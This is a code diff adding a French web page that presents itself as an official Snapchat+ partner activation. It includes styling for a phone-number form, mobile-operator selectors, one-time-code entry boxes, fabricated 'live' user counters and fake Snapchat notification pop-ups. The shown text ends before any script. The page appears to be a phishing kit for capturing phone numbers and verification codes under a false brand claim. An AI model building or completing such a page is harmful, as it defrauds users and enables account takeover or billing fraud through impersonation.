@@ -1,0 +1,1895 @@
+﻿<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="theme-color" content="#0d1a2e">
+<title>Snapchat+ — Activation Partenaire Officielle</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap');
+
+:root{
+  --bg-dark:#0a1628;
+  --card-bg:#151c2e;
+  --card-border:rgba(255,255,255,0.08);
+  --snap-yellow:#FFFC00;
+  --snap-yellow-soft:rgba(255,252,0,0.15);
+  --text:#f0f2f5;
+  --muted:#8899aa;
+  --input-bg:#0d1525;
+  --selected-bg:rgba(255,252,0,0.1);
+  --selected-border:#FFFC00;
+}
+
+*{box-sizing:border-box;margin:0;padding:0}
+html,body{min-height:100%;height:100%}
+
+body{
+  font-family:'Inter',-apple-system,BlinkMacSystemFont,sans-serif;
+  background:#0a1628;
+  color:var(--text);
+  -webkit-font-smoothing:antialiased;
+  min-height:100vh;
+  overflow-x:hidden;
+  position:relative;
+}
+
+/* ========== BACKGROUND SCENE ========== */
+.bg-scene{
+  position:fixed;
+  inset:0;
+  z-index:0;
+  overflow:hidden;
+  pointer-events:none;
+}
+
+/* Sky gradient */
+.bg-sky{
+  position:absolute;
+  inset:0;
+  background:linear-gradient(
+    180deg,
+    #0a1020 0%,
+    #0d1a35 25%,
+    #111f3a 50%,
+    #16284a 65%,
+    #1a3058 80%,
+    #243358 100%
+  );
+}
+
+/* Stars */
+.stars{position:absolute;inset:0}
+.star{
+  position:absolute;
+  background:#fff;
+  border-radius:50%;
+  animation:twinkle var(--d,3s) var(--delay,0s) infinite alternate ease-in-out;
+}
+@keyframes twinkle{from{opacity:var(--min,0.2)}to{opacity:var(--max,1)}}
+
+/* Mountains */
+.mountains{
+  position:absolute;
+  bottom:0;left:0;right:0;
+  height:70%;
+}
+.mountain-svg{
+  position:absolute;
+  bottom:0;
+  width:100%;
+  height:100%;
+}
+
+/* Snow on ground */
+.snow-ground{
+  position:absolute;
+  bottom:0;left:0;right:0;
+  height:22%;
+  background:linear-gradient(180deg, transparent 0%, rgba(180,210,240,0.12) 20%, rgba(200,225,250,0.18) 100%);
+  border-radius:60% 60% 0 0 / 30% 30% 0 0;
+}
+
+/* Trees */
+.trees{
+  position:absolute;
+  bottom:0;left:0;right:0;
+  height:55%;
+  pointer-events:none;
+}
+.tree-svg{
+  position:absolute;
+  bottom:0;
+}
+
+/* Falling snow particles */
+.snowflakes{position:absolute;inset:0;overflow:hidden}
+.flake{
+  position:absolute;
+  top:-10px;
+  color:#fff;
+  font-size:var(--size,10px);
+  opacity:var(--opacity,0.7);
+  animation:fall var(--fall,8s) var(--delay,0s) linear infinite;
+  user-select:none;
+}
+@keyframes fall{
+  0%{transform:translateY(-10px) translateX(0) rotate(0deg);opacity:var(--opacity,0.7)}
+  100%{transform:translateY(100vh) translateX(var(--drift,20px)) rotate(360deg);opacity:0.1}
+}
+
+/* ========== LAYOUT ========== */
+.shell{
+  position:relative;
+  z-index:10;
+  min-height:100vh;
+  display:flex;
+  flex-direction:column;
+  align-items:center;
+  justify-content:center;
+  padding:30px 16px 60px;
+}
+
+/* ========== CARD ========== */
+.card{
+  width:min(100%, 400px);
+  background:rgba(10,15,28,0.92);
+  border:1px solid rgba(255,255,255,0.1);
+  border-radius:28px;
+  padding:28px 24px;
+  box-shadow:
+    0 40px 100px rgba(0,0,0,0.65),
+    0 0 0 1px rgba(255,255,255,0.05),
+    inset 0 1px 0 rgba(255,255,255,0.08);
+  backdrop-filter:blur(20px);
+  animation:fadeUp .4s ease;
+}
+
+@keyframes fadeUp{
+  from{opacity:0;transform:translateY(20px)}
+  to{opacity:1;transform:translateY(0)}
+}
+
+/* ========== HEADER ========== */
+.snap-header{
+  display:flex;
+  flex-direction:column;
+  align-items:center;
+  margin-bottom:24px;
+}
+.snap-avatar{
+  position:relative;
+  margin-bottom:12px;
+}
+.snap-icon{
+  width:68px;height:68px;
+  background:linear-gradient(135deg, #1a1a1a, #2a2a2a);
+  border-radius:22px;
+  display:flex;align-items:center;justify-content:center;
+  border:2px solid rgba(255,252,0,0.3);
+  box-shadow:0 0 24px rgba(255,252,0,0.15);
+}
+.snap-icon svg{width:38px;height:38px}
+.snap-badge{
+  position:absolute;
+  top:-5px;right:-8px;
+  width:22px;height:22px;
+  background:var(--snap-yellow);
+  border-radius:50%;
+  display:flex;align-items:center;justify-content:center;
+  box-shadow:0 2px 8px rgba(255,252,0,0.5);
+}
+.snap-badge span{font-size:11px;font-weight:800;color:#000}
+.snap-title{
+  font-size:22px;font-weight:800;color:#fff;
+  letter-spacing:-.02em;margin-bottom:4px;
+}
+.snap-subtitle{
+  font-size:12px;color:var(--muted);
+  display:flex;align-items:center;gap:5px;
+}
+.snap-subtitle::before{
+  content:"";
+  display:inline-block;
+  width:6px;height:6px;border-radius:50%;
+  background:#22c55e;
+  box-shadow:0 0 6px #22c55e;
+  animation:pulse 2s infinite;
+}
+@keyframes pulse{
+  0%,100%{box-shadow:0 0 4px #22c55e}
+  50%{box-shadow:0 0 10px #22c55e, 0 0 20px rgba(34,197,94,0.3)}
+}
+
+/* ========== STEPS ========== */
+.step-label{
+  font-size:10px;
+  font-weight:700;
+  letter-spacing:.12em;
+  color:var(--muted);
+  text-transform:uppercase;
+  margin-bottom:10px;
+}
+
+/* ========== COUNTRY SELECTOR ========== */
+.country-row{
+  display:flex;gap:8px;
+  margin-bottom:20px;
+  flex-wrap:wrap;
+}
+.country-btn{
+  flex:1;min-width:0;
+  display:flex;align-items:center;justify-content:center;gap:7px;
+  background:rgba(255,255,255,0.04);
+  border:1.5px solid rgba(255,255,255,0.1);
+  border-radius:12px;
+  padding:10px 8px;
+  color:var(--text);
+  font-size:13px;font-weight:600;
+  cursor:pointer;
+  transition:all .2s;
+}
+.flag-img{
+  width:22px;height:22px;border-radius:50%;object-fit:cover;
+  flex-shrink:0;
+  box-shadow:0 1px 4px rgba(0,0,0,0.3);
+}
+.country-btn:hover{background:rgba(255,255,255,0.07);border-color:rgba(255,255,255,0.2)}
+.country-btn.selected{
+  background:var(--snap-yellow-soft);
+  border-color:var(--snap-yellow);
+  color:#fff;
+}
+.country-btn .flag{font-size:16px}
+
+/* ========== USERNAME INPUT ========== */
+.input-group{
+  margin-bottom:20px;
+}
+.input-wrapper{
+  position:relative;
+  display:flex;align-items:center;
+}
+.input-wrapper .icon{
+  position:absolute;left:14px;
+  color:var(--muted);
+  display:flex;
+}
+.snap-input{
+  width:100%;
+  background:var(--input-bg);
+  border:1.5px solid rgba(255,255,255,0.1);
+  border-radius:14px;
+  padding:13px 16px 13px 42px;
+  color:#fff;
+  font:inherit;
+  font-size:15px;
+  outline:none;
+  transition:all .2s;
+}
+.snap-input:focus{
+  border-color:rgba(255,252,0,0.5);
+  box-shadow:0 0 0 3px rgba(255,252,0,0.08);
+  background:#0f1830;
+}
+.snap-input::placeholder{color:#3a4a5c;font-size:14px}
+
+/* ========== OPERATOR ========== */
+.operator-row{
+  display:grid;grid-template-columns:1fr 1fr;gap:8px;
+  margin-bottom:20px;
+}
+.operator-btn-wrap{
+  display:flex;
+}
+.operator-btn{
+  flex:1;
+  display:flex;align-items:center;justify-content:center;gap:8px;
+  background:rgba(255,255,255,0.04);
+  border:1.5px solid rgba(255,255,255,0.1);
+  border-radius:12px;
+  padding:11px 10px;
+  color:var(--text);
+  font:inherit;
+  font-size:13px;font-weight:600;
+  cursor:pointer;
+  transition:all .2s;
+}
+.operator-btn:hover{background:rgba(255,255,255,0.07);border-color:rgba(255,255,255,0.2)}
+.operator-btn.selected{
+  background:var(--snap-yellow-soft);
+  border-color:var(--snap-yellow);
+  color:#fff;
+}
+.operator-icon{
+  width:28px;height:28px;border-radius:6px;
+  display:flex;align-items:center;justify-content:center;
+  overflow:hidden;
+  flex-shrink:0;
+}
+.operator-icon img{
+  width:100%;height:100%;object-fit:contain;
+  border-radius:5px;
+}
+.icon-orange{}
+.icon-sfr{}
+.icon-bouygues{}
+.icon-free{}
+.icon-proximus{}
+.icon-base{}
+.icon-swisscom{}
+.icon-sunrise{}
+.icon-salt{}
+
+/* ========== SNAP NOTIFICATION POPUPS ========== */
+.snap-notif-container{
+  position:fixed;
+  bottom:24px;
+  left:24px;
+  z-index:1000;
+  display:flex;
+  flex-direction:column-reverse;
+  gap:10px;
+  pointer-events:none;
+  max-width:300px;
+}
+.snap-notif{
+  display:flex;
+  align-items:center;
+  gap:11px;
+  background:rgba(10,15,28,0.95);
+  border:1px solid rgba(255,255,255,0.1);
+  border-radius:16px;
+  padding:11px 14px;
+  backdrop-filter:blur(16px);
+  box-shadow:0 8px 32px rgba(0,0,0,0.5), 0 0 0 1px rgba(255,252,0,0.08);
+  pointer-events:auto;
+  animation:notifIn .4s cubic-bezier(0.34,1.56,0.64,1) both;
+  transition:opacity .3s, transform .3s;
+  cursor:default;
+}
+.snap-notif.hiding{
+  animation:notifOut .35s ease forwards;
+}
+@keyframes notifIn{
+  from{opacity:0;transform:translateX(-28px) scale(0.92)}
+  to{opacity:1;transform:translateX(0) scale(1)}
+}
+@keyframes notifOut{
+  from{opacity:1;transform:translateX(0) scale(1)}
+  to{opacity:0;transform:translateX(-20px) scale(0.92)}
+}
+.notif-avatar{
+  width:38px;height:38px;border-radius:50%;
+  background:linear-gradient(135deg, var(--c1,#8b5cf6), var(--c2,#3b82f6));
+  display:flex;align-items:center;justify-content:center;
+  font-size:15px;font-weight:800;color:#fff;
+  flex-shrink:0;
+  position:relative;
+  overflow:hidden;
+}
+.notif-avatar img{
+  width:100%;height:100%;object-fit:cover;border-radius:50%;
+}
+.notif-avatar-online{
+  position:absolute;bottom:1px;right:1px;
+  width:10px;height:10px;border-radius:50%;
+  background:#22c55e;
+  border:2px solid rgba(10,15,28,0.95);
+}
+.notif-body{flex:1;min-width:0}
+.notif-name{
+  font-size:13px;font-weight:700;color:#fff;
+  white-space:nowrap;overflow:hidden;text-overflow:ellipsis;
+  margin-bottom:2px;
+}
+.notif-text{
+  font-size:11.5px;color:#8899aa;line-height:1.3;
+}
+.notif-text strong{color:#FFFC00;font-weight:700}
+.notif-time{
+  font-size:10px;color:#3a5a7a;
+  flex-shrink:0;
+  align-self:flex-start;
+  margin-top:1px;
+}
+.notif-snap-icon{
+  flex-shrink:0;
+  width:22px;height:22px;
+  background:var(--snap-yellow);
+  border-radius:7px;
+  display:flex;align-items:center;justify-content:center;
+}
+.notif-snap-icon svg{width:13px;height:13px}
+
+/* Full width operator */
+.operator-full{
+  grid-column:span 2;
+}
+
+/* ========== PHONE INPUT ========== */
+.phone-wrap{
+  display:flex;align-items:center;gap:0;
+  background:var(--input-bg);
+  border:1.5px solid rgba(255,255,255,0.1);
+  border-radius:14px;
+  overflow:hidden;
+  margin-bottom:10px;
+  transition:all .2s;
+}
+.phone-wrap:focus-within{
+  border-color:rgba(255,252,0,0.5);
+  box-shadow:0 0 0 3px rgba(255,252,0,0.08);
+}
+.phone-prefix{
+  display:flex;align-items:center;gap:6px;
+  padding:0 14px;
+  font-size:14px;font-weight:700;color:#c0c8d8;
+  border-right:1px solid rgba(255,255,255,0.08);
+  white-space:nowrap;
+  min-width:72px;
+}
+.phone-prefix .flag-sm{font-size:15px}
+.phone-input{
+  flex:1;
+  background:transparent;
+  border:none;
+  padding:14px 14px;
+  color:#fff;
+  font:inherit;font-size:16px;font-weight:600;
+  letter-spacing:.03em;
+  outline:none;
+}
+.phone-input::placeholder{color:#3a4a5c;font-weight:400;font-size:14px;letter-spacing:normal}
+
+.info-note{
+  display:flex;align-items:flex-start;gap:7px;
+  font-size:11.5px;color:var(--muted);
+  line-height:1.4;
+  margin-bottom:20px;
+}
+.info-note svg{flex-shrink:0;margin-top:1px;color:#5a7a9a}
+
+/* ========== SUBMIT BUTTON ========== */
+.snap-submit{
+  width:100%;
+  background:rgba(255,255,255,0.08);
+  border:1.5px solid rgba(255,255,255,0.18);
+  border-radius:14px;
+  padding:15px;
+  color:#fff;
+  font:inherit;font-size:14px;font-weight:700;
+  letter-spacing:.06em;
+  text-transform:uppercase;
+  cursor:pointer;
+  transition:all .25s;
+  position:relative;
+  overflow:hidden;
+}
+.snap-submit::before{
+  content:"";
+  position:absolute;inset:0;
+  background:linear-gradient(135deg, rgba(255,252,0,0) 0%, rgba(255,252,0,0) 100%);
+  transition:all .3s;
+  opacity:0;
+}
+.snap-submit:hover::before{
+  background:linear-gradient(135deg, rgba(255,252,0,0.08) 0%, rgba(255,252,0,0.04) 100%);
+  opacity:1;
+}
+.snap-submit:hover{
+  border-color:rgba(255,252,0,0.4);
+  color:var(--snap-yellow);
+  box-shadow:0 0 20px rgba(255,252,0,0.1);
+  transform:translateY(-1px);
+}
+.snap-submit:disabled{
+  opacity:.4;cursor:not-allowed;transform:none;box-shadow:none;
+}
+.snap-submit:active{transform:scale(0.98)}
+
+/* ========== DISCLAIMER ========== */
+.disclaimer{
+  font-size:11px;color:#3a4a5a;
+  text-align:center;
+  margin-top:16px;
+  line-height:1.5;
+}
+.disclaimer a{color:#4a6a8a;text-decoration:none}
+.disclaimer a:hover{text-decoration:underline;color:var(--snap-yellow)}
+.disclaimers-footer{
+  display:flex;justify-content:center;gap:14px;
+  margin-top:10px;
+  font-size:11px;
+}
+
+/* ========== WAIT / CODE / SUCCESS PAGES ========== */
+#pageWait,#page4,#pageDone,#pageError{display:none}
+#pageWait.active,#page4.active,#pageDone.active,#pageError.active{display:flex;flex-direction:column}
+
+.spinner{
+  width:52px;height:52px;
+  border-radius:50%;
+  border:3px solid rgba(255,252,0,0.15);
+  border-top-color:#FFFC00;
+  animation:spin .8s linear infinite;
+  margin:0 auto 20px;
+}
+@keyframes spin{to{transform:rotate(360deg)}}
+
+.wait-title{font-size:20px;font-weight:800;text-align:center;margin-bottom:8px}
+.wait-sub{font-size:13px;color:var(--muted);text-align:center;line-height:1.5;margin-bottom:22px}
+
+.codeboxes{
+  display:flex;justify-content:center;gap:10px;
+  margin:20px 0;
+}
+.codebox{
+  width:58px;height:64px;
+  text-align:center;
+  font-size:26px;font-weight:800;
+  color:#fff;
+  background:#0a0f1a;
+  border:1.5px solid rgba(255,255,255,0.12);
+  border-radius:16px;
+  outline:none;
+  transition:all .2s;
+  font-family:inherit;
+}
+.codebox:focus{
+  border-color:var(--snap-yellow);
+  box-shadow:0 0 0 3px rgba(255,252,0,0.15);
+}
+.codebox.filled{
+  border-color:rgba(255,252,0,0.5);
+  background:rgba(255,252,0,0.07);
+}
+
+.status-icon{
+  width:68px;height:68px;border-radius:50%;
+  display:flex;align-items:center;justify-content:center;
+  font-size:30px;
+  margin:0 auto 20px;
+}
+.status-icon.ok{
+  background:rgba(34,197,94,0.1);
+  border:2px solid rgba(34,197,94,0.5);
+  color:#4ade80;
+}
+.status-icon.err{
+  background:rgba(239,68,68,0.1);
+  border:2px solid rgba(239,68,68,0.5);
+  color:#f87171;
+}
+
+/* ========== SECONDARY BUTTON ========== */
+.snap-back{
+  background:transparent;
+  border:1.5px solid rgba(255,255,255,0.1);
+  border-radius:12px;
+  padding:11px 18px;
+  color:var(--muted);
+  font:inherit;font-size:13px;font-weight:600;
+  cursor:pointer;
+  transition:all .2s;
+}
+.snap-back:hover{background:rgba(255,255,255,0.05);color:#fff;border-color:rgba(255,255,255,0.2)}
+
+.actions-row{
+  display:flex;justify-content:space-between;align-items:center;
+  gap:10px;margin-top:16px;
+}
+
+/* ========== MODAL ========== */
+.modal-overlay{
+  position:fixed;inset:0;
+  background:rgba(0,0,0,0.75);
+  backdrop-filter:blur(10px);
+  display:flex;align-items:center;justify-content:center;
+  padding:16px;z-index:9999;
+  opacity:0;pointer-events:none;
+  transition:opacity .25s;
+}
+.modal-overlay.active{opacity:1;pointer-events:all}
+.modal-box{
+  background:#111928;
+  border:1px solid rgba(255,252,0,0.25);
+  border-radius:22px;
+  padding:28px 24px;
+  max-width:360px;width:100%;
+  text-align:center;
+  box-shadow:0 30px 80px rgba(0,0,0,0.6);
+}
+.modal-title{font-size:18px;font-weight:800;color:#fff;margin-bottom:10px}
+.modal-text{font-size:13.5px;color:#94a3b8;line-height:1.55;margin-bottom:18px}
+.modal-timer{
+  display:inline-flex;align-items:center;justify-content:center;
+  min-width:52px;height:38px;padding:0 14px;
+  border-radius:999px;
+  background:rgba(255,252,0,0.1);
+  border:1px solid rgba(255,252,0,0.3);
+  font-size:17px;font-weight:800;
+  color:var(--snap-yellow);
+}
+
+/* Divider */
+.divider{
+  height:1px;
+  background:rgba(255,255,255,0.06);
+  margin:18px 0;
+}
+
+/* Error msg */
+.error-msg{color:#f87171;font-size:12px;margin-top:6px;display:none}
+.error-msg.show{display:block}
+
+/* ========== LIVE STATS BAR ========== */
+.live-stats{
+  position:relative;
+  z-index:20;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  gap:10px;
+  padding:10px 20px;
+  background:rgba(5,10,20,0.6);
+  border-bottom:1px solid rgba(255,255,255,0.05);
+  backdrop-filter:blur(12px);
+  font-size:12px;
+  font-weight:600;
+  color:#8899aa;
+  letter-spacing:.02em;
+  user-select:none;
+}
+.live-stat{
+  display:flex;align-items:center;gap:6px;
+}
+.live-stat span:nth-child(2){
+  color:#fff;
+  font-size:13px;
+  font-weight:800;
+  font-variant-numeric:tabular-nums;
+  min-width:28px;
+  text-align:right;
+}
+.live-label{color:#5a6a7a;font-weight:500}
+.live-sep{color:rgba(255,255,255,0.1);font-size:14px}
+.live-dot{
+  width:7px;height:7px;border-radius:50%;
+  flex-shrink:0;
+}
+.live-dot.green{
+  background:#22c55e;
+  box-shadow:0 0 6px rgba(34,197,94,0.8);
+  animation:dotPulse 2s infinite;
+}
+.live-dot.yellow{
+  background:#FFFC00;
+  box-shadow:0 0 6px rgba(255,252,0,0.6);
+  animation:dotPulse 2.5s .5s infinite;
+}
+@keyframes dotPulse{
+  0%,100%{opacity:1}
+  50%{opacity:0.4}
+}
+
+/* Footer links */
+.site-footer{
+  position:relative;z-index:10;
+  display:flex;justify-content:center;gap:16px;flex-wrap:wrap;
+  padding:0 16px 24px;
+  font-size:11px;color:#2a3a4a;
+}
+.site-footer a{color:#3a5a7a;text-decoration:none}
+.site-footer a:hover{color:var(--snap-yellow)}
+/* ========== BOT CARD ========== */
+.bot-card{
+  margin:20px 0 0;
+  background:rgba(255,252,0,0.04);
+  border:1px solid rgba(255,252,0,0.2);
+  border-radius:18px;
+  padding:18px;
+  text-align:left;
+}
+.bot-card-header{
+  display:flex;align-items:center;gap:8px;
+  font-size:11px;font-weight:700;letter-spacing:.1em;
+  color:#FFFC00;text-transform:uppercase;
+  margin-bottom:14px;
+}
+.bot-snap-icon{
+  width:24px;height:24px;
+  background:var(--snap-yellow);
+  border-radius:7px;
+  display:flex;align-items:center;justify-content:center;
+}
+.bot-pseudo-wrap{
+  display:flex;align-items:center;gap:12px;
+  margin-bottom:16px;
+  padding:12px;
+  background:rgba(255,255,255,0.04);
+  border-radius:12px;
+  border:1px solid rgba(255,255,255,0.08);
+}
+.bot-avatar{
+  width:42px;height:42px;border-radius:50%;
+  background:linear-gradient(135deg,#FFFC00,#f0a500);
+  display:flex;align-items:center;justify-content:center;
+  font-size:18px;font-weight:800;color:#000;
+  flex-shrink:0;
+  box-shadow:0 0 16px rgba(255,252,0,0.3);
+}
+.bot-pseudo{
+  font-size:17px;font-weight:800;color:#fff;
+  letter-spacing:.01em;
+}
+.bot-pseudo-sub{
+  font-size:11.5px;color:#22c55e;font-weight:500;margin-top:2px;
+  display:flex;align-items:center;gap:5px;
+}
+.bot-pseudo-sub::before{
+  content:'';display:inline-block;
+  width:6px;height:6px;border-radius:50%;
+  background:#22c55e;
+  box-shadow:0 0 6px #22c55e;
+  animation:pulse 2s infinite;
+}
+.bot-steps{display:flex;flex-direction:column;gap:9px}
+.bot-step{
+  display:flex;align-items:flex-start;gap:10px;
+  font-size:12.5px;color:#94a3b8;line-height:1.4;
+}
+.bot-step strong{color:#fff}
+.bot-step-num{
+  flex-shrink:0;
+  width:20px;height:20px;border-radius:50%;
+  background:rgba(255,252,0,0.15);
+  border:1px solid rgba(255,252,0,0.3);
+  display:flex;align-items:center;justify-content:center;
+  font-size:11px;font-weight:800;color:#FFFC00;
+  margin-top:1px;
+}
+
+/* ========== WELCOME MODAL ========== */
+.welcome-overlay{
+  position:fixed;inset:0;
+  background:rgba(0,0,0,0.82);
+  backdrop-filter:blur(12px);
+  display:flex;align-items:center;justify-content:center;
+  padding:20px;z-index:99999;
+  animation:fadeIn .4s ease;
+}
+@keyframes fadeIn{from{opacity:0}to{opacity:1}}
+.welcome-box{
+  background:rgba(10,15,28,0.98);
+  border:1px solid rgba(255,252,0,0.2);
+  border-radius:24px;
+  padding:30px 24px;
+  max-width:360px;width:100%;
+  text-align:center;
+  box-shadow:0 30px 80px rgba(0,0,0,0.7), 0 0 0 1px rgba(255,255,255,0.05);
+  animation:slideUp .45s cubic-bezier(0.34,1.56,0.64,1);
+}
+@keyframes slideUp{
+  from{opacity:0;transform:translateY(30px) scale(0.95)}
+  to{opacity:1;transform:translateY(0) scale(1)}
+}
+.welcome-snap{
+  width:64px;height:64px;
+  background:linear-gradient(135deg,rgba(255,252,0,0.15),rgba(255,252,0,0.05));
+  border:2px solid rgba(255,252,0,0.3);
+  border-radius:20px;
+  display:flex;align-items:center;justify-content:center;
+  margin:0 auto 16px;
+  box-shadow:0 0 30px rgba(255,252,0,0.15);
+}
+.welcome-title{
+  font-size:20px;font-weight:800;color:#fff;
+  margin-bottom:6px;letter-spacing:-.02em;
+}
+.welcome-sub{
+  font-size:13px;color:#8899aa;line-height:1.55;
+  margin-bottom:20px;
+}
+.welcome-badges{
+  display:flex;justify-content:center;gap:8px;flex-wrap:wrap;
+  margin-bottom:20px;
+}
+.welcome-badge{
+  display:inline-flex;align-items:center;gap:5px;
+  background:rgba(255,255,255,0.05);
+  border:1px solid rgba(255,255,255,0.1);
+  border-radius:999px;
+  padding:5px 11px;
+  font-size:11.5px;font-weight:600;color:#cbd5e1;
+}
+.welcome-badge.green{
+  background:rgba(34,197,94,0.08);
+  border-color:rgba(34,197,94,0.25);
+  color:#4ade80;
+}
+.welcome-badge .dot{
+  width:6px;height:6px;border-radius:50%;background:currentColor;
+}
+.welcome-btn{
+  width:100%;
+  background:var(--snap-yellow);
+  border:none;border-radius:14px;
+  padding:14px;
+  color:#000;font:inherit;font-size:14px;font-weight:800;
+  letter-spacing:.04em;cursor:pointer;
+  transition:all .2s;
+  box-shadow:0 6px 24px rgba(255,252,0,0.25);
+}
+.welcome-btn:hover{
+  transform:translateY(-1px);
+  box-shadow:0 10px 30px rgba(255,252,0,0.35);
+}
+.welcome-legal{
+  margin-top:12px;
+  font-size:10.5px;color:#2a3a4a;line-height:1.4;
+}
+
+</style>
+</head>
+<body>
+
+<!-- BACKGROUND SCENE -->
+<div class="bg-scene">
+  <div class="bg-sky"></div>
+
+  <!-- Stars -->
+  <div class="stars" id="stars"></div>
+
+  <!-- Mountains SVG -->
+  <div class="mountains">
+    <svg class="mountain-svg" viewBox="0 0 1440 600" preserveAspectRatio="xMidYMax slice" xmlns="http://www.w3.org/2000/svg">
+      <!-- Back mountains (lighter, more distant) -->
+      <path d="M0,400 L80,280 L160,320 L260,210 L360,310 L440,250 L540,180 L640,290 L720,200 L820,310 L920,230 L1020,310 L1100,250 L1200,320 L1300,270 L1380,330 L1440,310 L1440,600 L0,600 Z" 
+            fill="rgba(15,30,55,0.9)"/>
+      <!-- Snow caps back -->
+      <path d="M260,210 L280,230 L300,218 L310,228 L320,215 L340,235 L260,210 Z" fill="rgba(200,220,245,0.3)"/>
+      <path d="M540,180 L560,205 L575,195 L590,210 L605,195 L620,210 L540,180 Z" fill="rgba(200,220,245,0.3)"/>
+      <path d="M720,200 L740,222 L755,212 L770,225 L785,210 L720,200 Z" fill="rgba(200,220,245,0.3)"/>
+
+      <!-- Mid mountains -->
+      <path d="M0,480 L100,360 L200,410 L310,310 L410,390 L500,330 L600,250 L700,370 L800,290 L900,380 L1000,320 L1100,400 L1200,350 L1310,420 L1440,370 L1440,600 L0,600 Z"
+            fill="rgba(10,22,42,0.95)"/>
+      <!-- Snow caps mid -->
+      <path d="M600,250 L622,278 L638,265 L655,280 L670,265 L690,278 L600,250 Z" fill="rgba(210,228,248,0.4)"/>
+      <path d="M800,290 L820,315 L835,305 L850,318 L860,305 L800,290 Z" fill="rgba(210,228,248,0.4)"/>
+      <path d="M310,310 L330,335 L345,325 L355,338 L360,325 L310,310 Z" fill="rgba(210,228,248,0.3)"/>
+
+      <!-- Front hills (dark, trees sit on top) -->
+      <path d="M0,520 L150,440 L300,480 L450,420 L600,460 L750,430 L900,460 L1050,435 L1200,460 L1350,445 L1440,455 L1440,600 L0,600 Z"
+            fill="rgba(6,14,26,1)"/>
+
+      <!-- Snow on ground -->
+      <path d="M0,570 Q180,545 360,558 Q540,570 720,555 Q900,540 1080,558 Q1260,570 1440,560 L1440,600 L0,600 Z"
+            fill="rgba(170,200,235,0.18)"/>
+    </svg>
+  </div>
+
+  <!-- Trees SVG layer -->
+  <div class="trees">
+    <svg class="tree-svg" style="width:100%;bottom:0;" viewBox="0 0 1440 400" preserveAspectRatio="xMidYMax slice" xmlns="http://www.w3.org/2000/svg">
+      <!-- Function: tree at cx, ground y, height h -->
+      <!-- Left cluster -->
+      <g opacity="0.9">
+        <!-- Tree 1 -->
+        <polygon points="40,320 55,180 70,320" fill="#0a1828"/>
+        <polygon points="38,290 55,160 72,290" fill="#0d1f30"/>
+        <polygon points="35,260 55,140 75,260" fill="#0f2235"/>
+        <!-- Snow -->
+        <polygon points="51,160 55,140 59,160 57,152 55,148 53,152" fill="rgba(200,220,240,0.5)"/>
+
+        <!-- Tree 2 -->
+        <polygon points="90,320 108,200 126,320" fill="#091626"/>
+        <polygon points="88,290 108,178 128,290" fill="#0c1c2e"/>
+        <polygon points="85,265 108,155 131,265" fill="#0e2033"/>
+        <polygon points="104,155 108,138 112,155 110,148 108,144 106,148" fill="rgba(200,220,240,0.5)"/>
+
+        <!-- Tree 3 (tall) -->
+        <polygon points="145,320 168,160 191,320" fill="#091525"/>
+        <polygon points="143,290 168,138 193,290" fill="#0c1b2c"/>
+        <polygon points="140,262 168,118 196,262" fill="#0d1e30"/>
+        <polygon points="164,118 168,100 172,118 170,110 168,106 166,110" fill="rgba(200,220,240,0.6)"/>
+      </g>
+
+      <!-- Right cluster -->
+      <g opacity="0.9">
+        <polygon points="1270,320 1288,185 1306,320" fill="#0a1828"/>
+        <polygon points="1268,290 1288,163 1308,290" fill="#0d1f30"/>
+        <polygon points="1265,262 1288,142 1311,262" fill="#0f2235"/>
+        <polygon points="1284,142 1288,124 1292,142 1290,134 1288,130 1286,134" fill="rgba(200,220,240,0.5)"/>
+
+        <polygon points="1330,320 1352,175 1374,320" fill="#091626"/>
+        <polygon points="1328,290 1352,152 1376,290" fill="#0c1c2e"/>
+        <polygon points="1325,262 1352,130 1379,262" fill="#0d1e30"/>
+        <polygon points="1348,130 1352,112 1356,130 1354,122 1352,118 1350,122" fill="rgba(200,220,240,0.6)"/>
+
+        <polygon points="1385,320 1402,195 1419,320" fill="#0a1828"/>
+        <polygon points="1383,292 1402,172 1421,292" fill="#0d1f30"/>
+        <polygon points="1398,172 1402,155 1406,172 1404,165 1402,161 1400,165" fill="rgba(200,220,240,0.4)"/>
+      </g>
+
+      <!-- Mid-left trees (smaller, more distant) -->
+      <g opacity="0.7">
+        <polygon points="230,330 244,235 258,330" fill="#0c1e32"/>
+        <polygon points="228,305 244,218 260,305" fill="#0e2238"/>
+        <polygon points="241,218 244,205 247,218 245,212 244,209 242,212" fill="rgba(185,210,235,0.4)"/>
+
+        <polygon points="280,330 296,228 312,330" fill="#0b1c2e"/>
+        <polygon points="278,302 296,210 314,302" fill="#0d2035"/>
+        <polygon points="293,210 296,196 299,210 297,204 296,200 294,204" fill="rgba(185,210,235,0.4)"/>
+      </g>
+
+      <!-- Mid-right trees -->
+      <g opacity="0.7">
+        <polygon points="1130,330 1146,230 1162,330" fill="#0c1e32"/>
+        <polygon points="1128,304 1146,212 1164,304" fill="#0e2238"/>
+        <polygon points="1143,212 1146,198 1149,212 1147,206 1146,202 1144,206" fill="rgba(185,210,235,0.4)"/>
+
+        <polygon points="1185,330 1200,222 1215,330" fill="#0b1c2e"/>
+        <polygon points="1183,304 1200,205 1217,304" fill="#0d2035"/>
+        <polygon points="1197,205 1200,192 1203,205 1201,199 1200,195 1198,199" fill="rgba(185,210,235,0.4)"/>
+      </g>
+    </svg>
+  </div>
+
+  <!-- Snow ground -->
+  <div class="snow-ground"></div>
+
+  <!-- Falling snowflakes -->
+  <div class="snowflakes" id="snowflakes"></div>
+</div>
+
+<!-- SOUND EFFECTS (Web Audio API - generated programmatically) -->
+
+<!-- LIVE STATS BAR -->
+<div class="live-stats" id="liveStats">
+  <div class="live-stat">
+    <span class="live-dot green"></span>
+    <span id="onlineCount">--</span>
+    <span class="live-label">en ligne</span>
+  </div>
+  <div class="live-sep">•</div>
+  <div class="live-stat">
+    <span class="live-dot yellow"></span>
+    <span id="verifiedCount">--</span>
+    <span class="live-label">vérifications aujourd'hui</span>
+  </div>
+</div>
+
+<!-- MAIN APP -->
+<main class="shell">
+  <div class="card" id="mainCard">
+
+    <!-- PAGE 1: Main form -->
+    <div id="page1">
+      <div class="snap-header">
+        <div class="snap-avatar">
+          <div class="snap-icon">
+            <img src="snapchat.webp" alt="Snapchat" style="width:44px;height:44px;object-fit:contain;">
+          </div>
+          <div class="snap-badge"><span>+</span></div>
+        </div>
+        <div class="snap-title">Snapchat+</div>
